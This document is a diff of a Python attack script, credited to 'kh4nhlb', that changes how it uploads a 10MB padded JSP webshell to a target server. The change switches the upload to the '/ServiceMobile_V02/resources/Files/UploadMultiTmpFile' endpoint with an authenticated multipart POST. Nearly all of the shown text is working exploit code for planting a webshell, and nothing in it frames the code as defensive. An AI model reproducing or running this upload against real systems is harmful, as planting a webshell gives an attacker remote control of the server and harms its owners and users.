@@ -1,4 +1,5 @@
 # Author: kh4nhlb
+# Variant: UploadMultiTmpFile
 
 import socket, threading, re, time, struct
 
@@ -53,8 +54,8 @@ def make_request(filename):
 results = {}
 found = threading.Event()
 
-# ============ PHASE 0: Upload file 10MB ============
-print("[Phase 0] Upload JSP webshell 10MB...")
+# ============ PHASE 0: Upload file 10MB via UploadMultiTmpFile ============
+print("[Phase 0] Upload JSP webshell 10MB via UploadMultiTmpFile...")
 
 BOUNDARY = "----WebKitFormBoundary7MA4YWxk"
 file_content = (JSP_SHELL + "a" * (PAD_SIZE - len(JSP_SHELL))).encode()
@@ -64,12 +65,12 @@ multipart_body = (
     f'Content-Disposition: form-data; name="data"\r\n\r\n'
     f'{{"type":"5"}}\r\n'
     f"------{BOUNDARY}\r\n"
-    f'Content-Disposition: form-data; name="file"; filename="{JSP_FILENAME}"\r\n'
+    f'Content-Disposition: form-data; name="files"; filename="{JSP_FILENAME}"\r\n'
     f"Content-Type: application/octet-stream\r\n\r\n"
 ).encode() + file_content + f"\r\n------{BOUNDARY}--\r\n".encode()
 
 upload_req = (
-    f"POST /ServiceMobile_V02/resources/Files/UploadTmpFile HTTP/1.1\r\n"
+    f"POST /ServiceMobile_V02/resources/Files/UploadMultiTmpFile HTTP/1.1\r\n"
     f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
     f"Authorization: Bearer {TOKEN}\r\n"
     f"Content-Type: multipart/form-data; boundary=----{BOUNDARY}\r\n"
